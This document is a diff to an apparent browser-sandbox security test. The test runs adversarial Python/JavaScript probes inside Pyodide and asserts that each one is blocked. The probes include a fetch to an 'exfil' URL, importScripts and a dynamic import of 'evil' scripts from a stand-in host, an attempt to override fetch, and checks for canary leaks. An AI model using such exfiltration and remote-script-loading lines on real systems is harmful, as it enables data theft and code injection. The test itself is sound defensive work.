@@ -143,65 +143,79 @@ try {
 
   // Execute adversarial Python security probes inside Pyodide
   const attackScript = `
-import js, asyncio
+import js
 
-async def probe():
-    results = []
-    results.append("origin=" + str(getattr(js.self, "origin", "unknown")))
-    for prop in ["localStorage", "indexedDB", "caches", "Worker", "BroadcastChannel"]:
-        val = getattr(js.self, prop, None)
-        results.append(f"{prop}=" + ("NONE" if val is None else str(type(val))))
-    try:
-        js.eval("Object.defineProperty(self, 'fetch', { value: () => 'hacked' })")
-        results.append("redefine_fetch=ALLOWED")
-    except Exception as e:
-        results.append("redefine_fetch=BLOCKED")
-    try:
-        await js.fetch("https://example.com/exfil")
-        results.append("unrestricted_fetch=ALLOWED")
-    except Exception:
-        results.append("unrestricted_fetch=BLOCKED")
-    try:
-        js.eval("new BroadcastChannel('p20-canary-channel')")
-        results.append("bc_open=ALLOWED")
-    except Exception:
-        results.append("bc_open=BLOCKED")
-    try:
-        await js.eval("import('https://example.com/evil.mjs')")
-        results.append("dyn_import=ALLOWED")
-    except Exception:
-        results.append("dyn_import=BLOCKED")
-    try:
-        js.eval("importScripts('https://example.com/evil.js')")
-        results.append("import_scripts=ALLOWED")
-    except Exception:
-        results.append("import_scripts=BLOCKED")
-    print("\\n".join(results))
+results = []
+results.append("origin=" + str(getattr(js.self, "origin", "unknown")))
+for prop in ["localStorage", "indexedDB", "caches", "Worker", "BroadcastChannel"]:
+    val = getattr(js.self, prop, None)
+    results.append(f"{prop}=" + ("NONE" if val is None else str(type(val))))
+try:
+    js.eval("Object.defineProperty(self, 'fetch', { value: () => 'hacked' })")
+    results.append("redefine_fetch=ALLOWED")
+except Exception:
+    results.append("redefine_fetch=BLOCKED")
+try:
+    js.eval("new BroadcastChannel('p20-canary-channel')")
+    results.append("bc_open=ALLOWED")
+except Exception:
+    results.append("bc_open=BLOCKED")
+try:
+    js.eval("new XMLHttpRequest()")
+    results.append("xhr=ALLOWED")
+except Exception:
+    results.append("xhr=BLOCKED")
+try:
+    js.eval("importScripts('https://example.com/evil.js')")
+    results.append("import_scripts=ALLOWED")
+except Exception:
+    results.append("import_scripts=BLOCKED")
 
-await probe()
+js.eval("""
+self.__p20AsyncResults = 'PENDING';
+Promise.allSettled([
+  fetch('https://example.com/exfil').then(() => 'unrestricted_fetch=ALLOWED', e => 'unrestricted_fetch=BLOCKED'),
+  fetch('/api/health').then(() => 'same_origin_rel_fetch=ALLOWED', () => 'same_origin_rel_fetch=BLOCKED'),
+  import('https://example.com/evil.mjs').then(() => 'dyn_import=ALLOWED', () => 'dyn_import=BLOCKED')
+]).then((arr) => {
+  self.__p20AsyncResults = arr.map(x => x.value || x.reason).join('\\\\n');
+});
+""")
+print("\\n".join(results))
 `;
 
   const resProbe = await page.evaluate(async (code) => {
     const mgr = window.__GBCODER_NATIVE_RUNTIME__;
-    const projId = mgr.getSnapshot().projectId;
     return await mgr.execute({ entryFile: 'main.py' }, [
       { path: 'main.py', content: code, language: 'javascript' },
       { path: 'requirements.txt', content: '', language: 'javascript' },
     ]);
   }, attackScript);
 
+  await page.waitForTimeout(800);
+  const resAsyncProbe = await page.evaluate(async () => {
+    const mgr = window.__GBCODER_NATIVE_RUNTIME__;
+    return await mgr.execute({ entryFile: 'read_async.py' }, [
+      { path: 'read_async.py', content: 'import js\nprint(getattr(js.self, "__p20AsyncResults", "MISSING"))\n', language: 'javascript' },
+    ]);
+  });
+
   assert.equal(resProbe.ok, true, `Probe script failed: ${resProbe.stderr}`);
-  assert.ok(resProbe.stdout.includes('origin=null'), `Expected opaque origin=null, got: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('indexedDB=NONE'), `indexedDB must be inaccessible: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('caches=NONE'), `caches must be inaccessible: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('redefine_fetch=BLOCKED'), `fetch must not be overridable: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('unrestricted_fetch=BLOCKED'), `unrestricted fetch must be blocked: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('bc_open=BLOCKED'), `BroadcastChannel must be blocked: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('dyn_import=BLOCKED'), `dynamic import to unpinned host must be blocked: ${resProbe.stdout}`);
-  assert.ok(resProbe.stdout.includes('import_scripts=BLOCKED'), `importScripts to unpinned host must be blocked: ${resProbe.stdout}`);
+  assert.equal(resAsyncProbe.ok, true, `Async probe read failed: ${resAsyncProbe.stderr}`);
+  const combinedOut = `${resProbe.stdout}\n${resAsyncProbe.stdout}`;
+  assert.ok(combinedOut.includes('origin=null'), `Expected opaque origin=null, got: ${combinedOut}`);
+  assert.ok(combinedOut.includes('indexedDB=NONE'), `indexedDB must be inaccessible: ${combinedOut}`);
+  assert.ok(combinedOut.includes('caches=NONE'), `caches must be inaccessible: ${combinedOut}`);
+  assert.ok(combinedOut.includes('redefine_fetch=BLOCKED'), `fetch must not be overridable: ${combinedOut}`);
+  assert.ok(combinedOut.includes('bc_open=BLOCKED'), `BroadcastChannel must be blocked: ${combinedOut}`);
+  assert.ok(combinedOut.includes('xhr=BLOCKED'), `XMLHttpRequest must be blocked: ${combinedOut}`);
+  assert.ok(combinedOut.includes('import_scripts=BLOCKED'), `importScripts to unpinned host must be blocked: ${combinedOut}`);
+  assert.ok(combinedOut.includes('unrestricted_fetch=BLOCKED'), `unrestricted fetch must be blocked: ${combinedOut}`);
+  assert.ok(combinedOut.includes('same_origin_rel_fetch=BLOCKED'), `relative host fetch must be blocked: ${combinedOut}`);
+  assert.ok(combinedOut.includes('dyn_import=BLOCKED'), `dynamic import to unpinned host must be blocked: ${combinedOut}`);
 
   for (const canary of CANARIES) {
-    assert.ok(!resProbe.stdout.includes(canary) && !resProbe.stderr.includes(canary), `Canary leaked: ${canary}`);
+    assert.ok(!combinedOut.includes(canary) && !resProbe.stderr.includes(canary), `Canary leaked: ${canary}`);
   }
 
   // Test Pyodide entryFile traversal rejection
